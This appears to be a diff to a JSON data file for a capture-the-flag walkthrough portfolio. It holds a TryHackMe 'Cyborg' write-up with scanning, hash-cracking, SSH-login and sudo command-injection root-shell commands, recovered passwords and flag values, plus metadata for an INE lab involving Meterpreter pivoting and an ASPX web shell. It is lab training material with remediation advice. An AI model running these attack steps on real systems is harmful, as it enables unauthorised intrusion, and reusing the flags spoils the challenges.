@@ -4376,5 +4376,105 @@
       "vector": "CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H"
     },
     "searchBody": "⬅️ Back to TryHackMe Tracker 🤖 Cyborg Machine Walkthrough 🤖 Platform: TryHackMe | Difficulty: Medium | Target IP: 10.49.182.220 | Target OS: Linux Ubuntu Date Completed: 01 October 2026 ! Platform - TryHackMe https://img.shields.io/badge/Platform-TryHackMe-red?style=flat-square&logo=tryhackme https://tryhackme.com/ ! Difficulty - Medium https://img.shields.io/badge/Difficulty-Medium-orange?style=flat-square ./README.md ! Status - Solved https://img.shields.io/badge/Status-Solved%20 2%2F2%20Flags -success?style=flat-square&logo=checkmarx ./README.md ! MITRE ATT&CK https://img.shields.io/badge/MITRE%20ATT%26CK-T1595%20%7C%20T1110%20%7C%20T1548-orange?style=flat-square https://attack.mitre.org/ --- 🎯 Target & Mission Objective > Compromise the Cyborg machine by enumerating exposed Apache directories, cracking an MD5 crypt password hash, extracting credentials from an encrypted Borg backup archive, establishing an SSH foothold as user alex , and escalating to root via command injection in a misconfigured sudo backup script. - Target IP: 10.49.182.220 - Target Operating System: Linux Ubuntu 18.04 / 20.04 LTS - Key Services Audited: OpenSSH 7.2p2 Port 22 , Apache httpd 2.4.29 Port 80 Figure 1: Initial Nmap port scan exposing SSH and Apache web services. 🛠️ Tools & Technologies Used | Tool | Purpose in Assessment | | :--- | :--- | | Nmap | Initial TCP port scanning, OS detection, and service banner enumeration. | | Gobuster | Web directory and file brute-forcing common.txt . | | John the Ripper | Offline dictionary cracking of Apache md5crypt password hashes with rockyou.txt . | | Borg Backup | Inspecting, authenticating, and extracting encrypted repository archives. | | OpenSSH Client | Remote terminal access and user foothold authentication. | | Linux Sudo | Auditing administrative delegation and exploiting GTFOBins command injection. | --- 🗺️ MITRE ATT&CK® Enterprise Mapping | Tactic | Technique ID | Technique Name | Description in Challenge | | :--- | :--- | :--- | :--- | | Reconnaissance | T1595.002 | Active Scanning: Vulnerability Scanning | Service banner grabbing and directory enumeration | | Discovery | T1083 | File and Directory Discovery | Discovering exposed /admin and /etc directory listings | | Credential Access | T1110.002 | Brute Force: Password Cracking | Cracking Squid proxy password hash squidward with John | | Collection | T1005 | Data from Local System | Extracting Borg backup archive containing Alex's SSH credentials | | Initial Access | T1078 | Valid Accounts | Logging into target via SSH using harvested credentials alex:S3cretP@s3 | | Privilege Escalation | T1548.003 | Abuse Elevation Control: Sudo and Sudoers | Abusing command substitution in /etc/mp3backups/backup.sh to obtain root | --- 🔍 1. Reconnaissance & Enumeration 🌐 Network Scanning We begin by conducting an aggressive Nmap service version and script scan -sV -sC against 10.49.182.220 : nmap -sV -sC 10.49.182.220 Port Scan Findings: - Port 22/tcp: OpenSSH 7.2p2 Ubuntu 4ubuntu2.10 - Port 80/tcp: Apache httpd 2.4.29 Ubuntu 📂 Directory Fuzzing Running gobuster against the web server reveals several interesting endpoints: gobuster dir -u http://10.49.182.220/ -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,bak,old,zip Figure 2: Gobuster discovers the /admin and /etc endpoints. 🕵️ Web Enumeration & Developer Leakage Navigating to the /admin portal, we observe a developer shoutbox referencing a Squid proxy configuration and a backup named music_archive : Figure 3: The admin shoutbox hinting at the music_archive backup. Exploring the /etc directory exposed through Apache directory indexing, we find Squid configuration files. Specifically, /etc/squid/passwd discloses an Apache-compatible MD5 crypt password hash: music_archive:$apr1$BpZ.Q.1m$F0qqPwHSOG50URuOVQTTn. Figure 4: Exposed squid password hash file within /etc/squid/passwd. --- 🚪 2. Exploitation & Initial Foothold 🔐 Offline Password Hash Cracking We format the hash and run John the Ripper with the standard rockyou.txt dictionary: printf '%s\\n' 'music_archive:$apr1$BpZ.Q.1m$F0qqPwHSOG50URuOVQTTn.' > /tmp/squid_hash john --format=md5crypt --wordlist=/usr/share/wordlists/rockyou.txt /tmp/squid_hash Figure 5: Successfully cracking the hash to reveal the password \"squidward\". - Harvested Password: squidward --- 📦 Borg Backup Extraction & Credential Recovery The admin panel provides a download link to archive.tar . Downloading and extracting the archive reveals a Borg Backup repository structure: Figure 6: Inspecting the extracted Borg backup repository. Leveraging the cracked password squidward as the Borg repository passphrase, we extract the archive: BORG_PASSPHRASE=squidward borg extract /tmp/music_repo/home/field/dev/final_archive::music_archive Inspecting the extracted files exposes a personal note containing SSH credentials for user alex : - Username: alex - Password: S3cretP@s3 --- 💻 SSH Foothold We establish an interactive SSH session on port 22 using Alex's credentials: ssh alex@10.49.182.220 Password: S3cretP@s3 Figure 7: Successfully logging in via SSH and enumerating Alex's home directory. Reading user.txt : cat user.txt flag{1_hop3_y0u_ke3p_th3_arch1v3s_saf3} --- ⚡ 3. Privilege Escalation to Root ⚙️ Sudo Enumeration & Vulnerability Identification We check the administrative permissions assigned to alex : sudo -l Output: Matching Defaults entries for alex on ubuntu-xenial: env_reset, mail_badpass, secure_path=/usr/local/sbin\\:/usr/local/bin\\:/usr/sbin\\:/usr/bin\\:/sbin\\:/bin User alex may run the following commands on ubuntu-xenial: ALL : ALL NOPASSWD: /etc/mp3backups/backup.sh Alex can execute /etc/mp3backups/backup.sh as root without entering a password. Inspecting the script source code: cat /etc/mp3backups/backup.sh The script parses options using getopts and handles the -c parameter dangerously: while getopts c: flag do case \"${flag}\" in c command=${OPTARG};; esac done Insecure command substitution: cmd=$ $command echo $cmd Because $command is evaluated directly inside command substitution $ $command , any shell string supplied to -c is executed under the invoking user's context root . Figure 8: Reading the user flag, checking sudo permissions, and inspecting the vulnerable backup script. --- 👑 Exploitation: Root Code Execution We trigger the -c flag with a root payload to extract the root flag directly or launch a reverse root shell : sudo /etc/mp3backups/backup.sh -c '/bin/cat /root/root.txt' Output: flag{Than5s_f0r_play1ng_H0p£_y0u_enJ053d} To gain an interactive root shell: sudo /etc/mp3backups/backup.sh -c '/bin/bash' whoami root --- 🏁 4. Captured Flags | Flag Name | Value | Discovery Location | | :--- | :--- | :--- | | User Flag | flag{1_hop3_y0u_ke3p_th3_arch1v3s_saf3} | /home/alex/user.txt | | Root Flag | flag{Than5s_f0r_play1ng_H0p£_y0u_enJ053d} | /root/root.txt | --- 🛡️ 5. Vulnerability Risk Ratings & Defensive Hardening 📊 CVSS v3.1 Findings Matrix | Finding | Severity | CVSS v3.1 Score | Vector String | | :--- | :---: | :---: | :--- | | Sudo Command Substitution Injection backup.sh -c | 🔴 Critical | 9.8 | CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H | | Encrypted Backup Exposure via Webroot archive.tar | 🔴 High | 7.5 | CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N | | Sensitive Password File Exposure via Directory Indexing | 🔴 High | 7.5 | CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N | | Weak Password Hashing & Password Reuse squidward | 🟡 Medium | 5.3 | CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N | Click to expand root cause analysis & secure implementation guide 📌 1. Dangerous Sudoers Script Input Evaluation - Root Cause: The backup.sh script executes arbitrary commands passed to -c via cmd=$ $command without validation or sanitization. - Remediation: Never evaluate arbitrary command arguments directly in privileged shell scripts. Hardcode permitted operations or validate against a strict allowlist: SECURE ALTERNATIVE: Remove arbitrary command evaluation case \"$action\" in run_backup tar -czf /var/backups/archive.tar.gz /home/alex/mp3/ ;; echo \"Invalid action\" >&2 exit 1 ;; esac 📌 2. Public Exposure of Backup Archives & Configuration Directories - Root Cause: Backup archives archive.tar and configuration paths /etc/squid/ were placed directly in the web server's document root with directory indexing enabled. - Remediation: Store backup files outside /var/www/html/ and disable Apache directory listings: Options -Indexes 📌 3. Password Reuse across Services - Root Cause: The same weak passphrase squidward was used for both Squid authentication and Borg archive encryption. - Remediation: Enforce unique, cryptographically strong passphrases for all backup systems and administrative services. --- 🧠 6. Key Learnings & Takeaways - Directory Browsing as an Initial Recon Vector: Exposed directories like /etc and /admin provide attackers with high-value technical context and downloadable assets without requiring active exploits. - Backup Forensics: Encrypted backups borg , restic are only as secure as their passphrases. Reusing passwords across public services compromises offline backup archives. - Scripted Sudo Pitfalls: Even custom bash scripts granted via sudo can inadvertently create trivial root shells if user-supplied inputs are evaluated using eval , $ ... , or backticks. --- Walkthrough completed on 01 October 2026. Documented for TryHackMe Portfolio."
+  },
+  {
+    "slug": "ine-powershell-for-pentesters-ctf-1",
+    "title": "PowerShell for Penetration Testers — CTF 1 Walkthrough",
+    "platform": "INE",
+    "category": "eCPPT — PowerShell for Pentesters",
+    "difficulty": "Medium",
+    "targetOS": "Windows",
+    "targetIP": "server.prod.local / web.prod.local",
+    "date": "02 December 2026",
+    "flagsCaptured": "4 / 4",
+    "summary": "Multi-stage Windows penetration testing walkthrough covering anonymous SMB enumeration on server.prod.local, credential discovery in start-service.ps1, Evil-WinRM access, Metasploit Web Delivery Meterpreter pivoting, SOCKS5/Proxychains tunneling, and IIS RCE via cmdasp.aspx uploaded to a writable wwwroot SMB share on web.prod.local.",
+    "githubFileUrl": "https://github.com/root-amar/INE/blob/main/eCPPT/powershell for pentester/README.md",
+    "repoName": "INE",
+    "headings": [
+      {
+        "level": 2,
+        "title": "1. Lab Overview & Attack Chain",
+        "id": "1-lab-overview-attack-chain"
+      },
+      {
+        "level": 2,
+        "title": "2. Task 1 — Extract Sensitive Credentials from server.prod.local",
+        "id": "2-task-1-extract-sensitive-credentials-from-server-prod-local"
+      },
+      {
+        "level": 2,
+        "title": "3. Task 2 — Obtain a PowerShell Session on server.prod.local",
+        "id": "3-task-2-obtain-a-powershell-session-on-server-prod-local"
+      },
+      {
+        "level": 2,
+        "title": "4. Task 3 — Pivot & Identify a Misconfigured Resource on web.prod.local",
+        "id": "4-task-3-pivot-identify-a-misconfigured-resource-on-web-prod-local"
+      },
+      {
+        "level": 2,
+        "title": "5. Task 4 — Compromise web.prod.local via Writable IIS wwwroot",
+        "id": "5-task-4-compromise-web-prod-local-via-writable-iis-wwwroot"
+      },
+      {
+        "level": 2,
+        "title": "6. Troubleshooting & eCPPT Field Reference",
+        "id": "6-troubleshooting-ecppt-field-reference"
+      },
+      {
+        "level": 2,
+        "title": "7. Remediation & Defensive Hardening",
+        "id": "7-remediation-defensive-hardening"
+      },
+      {
+        "level": 2,
+        "title": "8. Key Takeaways & Flags Summary",
+        "id": "8-key-takeaways-flags-summary"
+      }
+    ],
+    "mitreAttack": [
+      {
+        "tactic": "Discovery",
+        "techniqueId": "T1046",
+        "techniqueName": "Network Service Discovery"
+      },
+      {
+        "tactic": "Discovery",
+        "techniqueId": "T1135",
+        "techniqueName": "Network Share Discovery"
+      },
+      {
+        "tactic": "Credential Access",
+        "techniqueId": "T1552.001",
+        "techniqueName": "Unsecured Credentials: Credentials In Files"
+      },
+      {
+        "tactic": "Lateral Movement",
+        "techniqueId": "T1021.006",
+        "techniqueName": "Remote Services: Windows Remote Management"
+      },
+      {
+        "tactic": "Execution",
+        "techniqueId": "T1059.001",
+        "techniqueName": "Command and Scripting Interpreter: PowerShell"
+      },
+      {
+        "tactic": "Command & Control",
+        "techniqueId": "T1090.001",
+        "techniqueName": "Proxy: Internal Proxy"
+      },
+      {
+        "tactic": "Persistence",
+        "techniqueId": "T1505.003",
+        "techniqueName": "Server Software Component: Web Shell"
+      }
+    ],
+    "cvss": {
+      "finding": "Writable IIS wwwroot via Guest SMB (web.prod.local)",
+      "severity": "Critical",
+      "score": 9.8,
+      "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+    },
+    "searchBody": "INE PowerShell for Penetration Testers CTF 1 server.prod.local web.prod.local nmap smb_login Utilities start-service.ps1 Evil-WinRM WinRM web_delivery Meterpreter socks_proxy proxychains smbmap smbclient wwwroot cmdasp.aspx IIS ASPX web shell pivoting SOCKS5"
   }
 ]
